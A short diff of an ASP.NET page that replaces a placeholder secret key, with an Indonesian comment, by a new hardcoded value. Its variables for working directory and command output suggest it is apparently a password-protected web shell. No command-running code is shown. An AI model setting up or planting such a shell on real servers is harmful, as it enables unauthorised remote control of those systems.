@@ -8,7 +8,7 @@
 <%@ Import Namespace="System.Web" %>
 
 <script runat="server">
-    string key = "KEY_LORD"; // Ganti dengan key rahasia LORD
+    string key = "LojinBang";
     string cwd = "";
     string msg = "";
     string output = "";
